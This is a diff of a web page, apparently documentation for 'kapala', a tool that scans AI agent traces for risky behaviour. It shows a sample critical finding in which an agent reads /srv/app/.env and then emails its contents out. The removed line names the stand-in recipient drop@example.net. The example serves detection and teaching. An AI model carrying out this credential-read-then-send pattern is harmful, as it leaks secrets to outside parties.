@@ -55,7 +55,7 @@
 <span class="sev-critical">[CRITICAL     ] KPL-2026-007  Credential read followed by an outbound tool</span>
   agent demo  tier protocol  events [3, 5]  2026-12-25T09:00:06Z
   - #3 tool_call read_file: args: path=/srv/app/.env
-  - #5 tool_call email: args: to=drop@example.net subject=config
+  - #5 tool_call email: tool: email
 <span class="resp">  response: Block the send, rotate what was read, and check the destination.</span>
 
 <span class="muted">7 findings in 10 events: 4 critical, 1 high, 2 medium</span></pre>
@@ -83,7 +83,7 @@
       the repo: four critical findings, one high, two medium, and the action to take for each.
     </p>
     <figure class="shot">
-      <img src="art/scan-output.png" alt="kapala scanning the sample trace: seven findings with rule id, tier, events and response" width="1200" height="790" loading="lazy">
+      <img src="art/scan-output.png" alt="kapala scanning the sample trace: seven findings with rule id, tier, events and response" width="1200" height="777" loading="lazy">
       <figcaption>Captured from the tool, not drawn. Every rule id, event index and response in the image is what the engine printed.</figcaption>
     </figure>
 
